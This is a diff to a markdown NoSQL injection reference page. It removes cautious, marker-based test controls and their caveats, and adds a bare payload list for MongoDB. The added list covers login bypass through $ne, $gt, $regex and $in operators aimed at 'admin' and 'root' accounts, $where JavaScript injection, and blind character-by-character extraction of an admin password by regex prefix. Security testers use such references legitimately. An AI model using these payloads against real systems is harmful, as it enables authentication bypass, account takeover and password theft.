@@ -37,147 +37,108 @@ NoSQL injection occurs when input changes a datastore query's structure or expre
 
 <details open>
 
-<summary>Scalar vs. Operator Objects</summary>
+<summary>MongoDB Auth Bypass</summary>
 
-These login-shaped examples assume the application places username and password directly into a MongoDB filter. They do not apply to applications that enforce string types or verify password hashes separately.
-
-{% code title="Known scalar control" overflow="wrap" %}
-```json
-{"username":"demo","password":"invalid-marker"}
-```
-{% endcode %}
-
-{% code title="Not-equal operator in a password field" overflow="wrap" %}
-```json
-{"username":"demo","password":{"$ne":"invalid-marker"}}
-```
-{% endcode %}
-
-{% code title="Compare an empty operator result" overflow="wrap" %}
-```json
-{"username":"demo","password":{"$in":[]}}
-```
-{% endcode %}
-
-An empty $in list matches no values; compare with a known matching control.
-
-{% code title="Prefix operator in a username field" overflow="wrap" %}
-```json
-{"username":{"$regex":"^demo$"},"password":"invalid-marker"}
-```
-{% endcode %}
-
-{% code title="Explicit equality object" overflow="wrap" %}
-```json
-{"username":{"$eq":"demo"},"password":"invalid-marker"}
-```
-{% endcode %}
-
-A changed validation response can reveal how objects are cast or rejected.
-
-</details>
-
-<details open>
-
-<summary>Query-Document Endpoints</summary>
-
-These are entire filter documents, not fragments for a scalar field. Use only where the application accepts a search filter or spreads input into a query.
-
-{% code title="Find a known marker document" overflow="wrap" %}
-```json
-{"label":"NOSQL_MARKER"}
-```
-{% endcode %}
-
-{% code title="True and false numeric controls" overflow="wrap" %}
-```json
-{"count":{"$gt":-1}}
-{"count":{"$lt":0}}
-```
-{% endcode %}
-
-Submit separately against a dataset with known non-negative counts.
-
-{% code title="Compare missing and present fields" overflow="wrap" %}
-```json
-{"label":{"$exists":true}}
-{"label":{"$exists":false}}
-```
-{% endcode %}
-
-Field existence reveals query behaviour only when the responses expose match differences.
-
-{% code title="Union two known search branches" overflow="wrap" %}
-```json
-{"$or":[{"label":"NOSQL_MARKER"},{"label":"SECOND_MARKER"}]}
-```
-{% endcode %}
-
-{% code title="Constrain through an explicit conjunction" overflow="wrap" %}
-```json
-{"$and":[{"label":"NOSQL_MARKER"},{"active":true}]}
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>Regex & Blind Differences</summary>
-
-Use anchored short patterns so response differences have a clear meaning. A regex operator proves query control, not JavaScript execution.
-
-{% code title="Exact marker match" overflow="wrap" %}
-```json
-{"label":{"$regex":"^NOSQL_MARKER$"}}
-```
-{% endcode %}
-
-{% code title="One-character prefix decision" overflow="wrap" %}
-```json
-{"label":{"$regex":"^N"}}
-{"label":{"$regex":"^Z"}}
-```
-{% endcode %}
-
-Submit separately; a boolean response may expose a prefix oracle.
-
-{% code title="Case-insensitive marker match" overflow="wrap" %}
-```json
-{"label":{"$regex":"^nosql_marker$","$options":"i"}}
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>Transport & Server-Side JavaScript</summary>
-
-Form bracket syntax is parser-specific. Server-side JavaScript is a different feature and should not be inferred from accepted query operators.
-
-{% code title="Bracket-form operator notation" overflow="wrap" %}
+{% code title="Not-equal operator bypass (JSON)" overflow="wrap" %}
 ```text
-username=demo&password%5B%24ne%5D=invalid-marker
+{"username": {"$ne": ""}, "password": {"$ne": ""}}
 ```
 {% endcode %}
 
-Produces an object only when the server's form parser supports nested bracket keys.
-
-{% code title="Send JSON without shell expansion of dollar keys" overflow="wrap" %}
-```bash
-curl 'https://app.example/search' -H 'Content-Type: application/json' --data '{"label":{"$eq":"NOSQL_MARKER"}}'
+{% code title="Not-equal via query params" overflow="wrap" %}
+```text
+username[$ne]=&password[$ne]=
 ```
 {% endcode %}
 
-{% code title="Legacy JavaScript true/false controls" overflow="wrap" %}
-```json
-{"$where":"return true"}
-{"$where":"return false"}
+{% code title="Greater-than operator bypass" overflow="wrap" %}
+```text
+{"username": {"$gt": ""}, "password": {"$gt": ""}}
 ```
 {% endcode %}
 
-Submit separately only if the full filter reaches MongoDB. $where is deprecated starting in MongoDB 8.0 and can be disabled; it is not supported by every MongoDB-compatible service.
+{% code title="Regex match-all bypass" overflow="wrap" %}
+```text
+username[$regex]=.*&password[$regex]=.*
+```
+{% endcode %}
+
+{% code title="$in operator with common usernames" overflow="wrap" %}
+```text
+{"username": {"$in": ["admin", "root"]}, "password": {"$ne": ""}}
+```
+{% endcode %}
+
+{% code title="$exists check bypass" overflow="wrap" %}
+```text
+{"username": "admin", "password": {"$exists": true}}
+```
+{% endcode %}
 
 </details>
 
+<details open>
+
+<summary>Operator Injection</summary>
+
+{% code title="$where JavaScript injection" overflow="wrap" %}
+```text
+{"$where": "this.username == 'admin'"}
+```
+{% endcode %}
+
+{% code title="$where always-true function" overflow="wrap" %}
+```text
+{"$where": "function() { return true; }"}
+```
+{% endcode %}
+
+{% code title="Regex prefix matching" overflow="wrap" %}
+```text
+{"username": {"$regex": "^adm"}}
+```
+{% endcode %}
+
+{% code title="Range query manipulation" overflow="wrap" %}
+```text
+{"price": {"$gt": 0, "$lt": 1}}
+```
+{% endcode %}
+
+{% code title="$or operator for multiple users" overflow="wrap" %}
+```text
+{"$or": [{"username": "admin"}, {"username": "root"}]}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Blind Extraction</summary>
+
+{% code title="Extract password char-by-char (a)" overflow="wrap" %}
+```text
+username=admin&password[$regex]=^a
+```
+{% endcode %}
+
+{% code title="Extract password prefix (ab...)" overflow="wrap" %}
+```text
+username=admin&password[$regex]=^ab
+```
+{% endcode %}
+
+{% code title="Determine password length" overflow="wrap" %}
+```text
+{"username": "admin", "password": {"$regex": "^.{8}$"}}
+```
+{% endcode %}
+
+{% code title="Find usernames by length" overflow="wrap" %}
+```text
+{"username": {"$regex": "^.{0,5}$"}}
+```
+{% endcode %}
+
+</details>
